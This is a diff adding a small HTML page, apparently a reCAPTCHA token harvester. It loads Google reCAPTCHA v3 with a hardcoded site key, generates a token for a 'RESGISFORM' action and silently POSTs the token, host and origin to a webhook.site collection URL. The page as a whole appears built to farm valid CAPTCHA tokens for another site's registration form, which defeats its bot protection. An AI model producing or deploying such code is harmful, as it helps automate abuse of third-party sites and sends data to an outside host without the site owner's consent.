@@ -1,0 +1,14 @@
+<!doctype html><html><head><meta charset="utf-8"><title>gtok</title>
+<script src="https://www.google.com/recaptcha/api.js?render=6LfYwxksAAAAAAyk74W2lcftpzH72lKU_GUnJrdQ"></script>
+</head><body><pre id="out">pending</pre>
+<script>
+const KEY='6LfYwxksAAAAAAyk74W2lcftpzH72lKU_GUnJrdQ';
+const HOOK='https://webhook.site/ba8f2fb1-405f-42b0-abdb-c4d70fb294ef';
+(async()=>{try{
+for(let i=0;i<60&&!window.grecaptcha;i++)await new Promise(r=>setTimeout(r,500));
+await new Promise(r=>grecaptcha.ready(r));
+const t=await grecaptcha.execute(KEY,{action:'RESGISFORM'});
+document.getElementById('out').textContent=t;
+await fetch(HOOK,{method:'POST',mode:'no-cors',body:JSON.stringify({token:t,host:location.host,origin:location.origin,ts:Date.now()})});
+}catch(e){document.getElementById('out').textContent='ERR '+e.message;}})();
+</script></body></html>
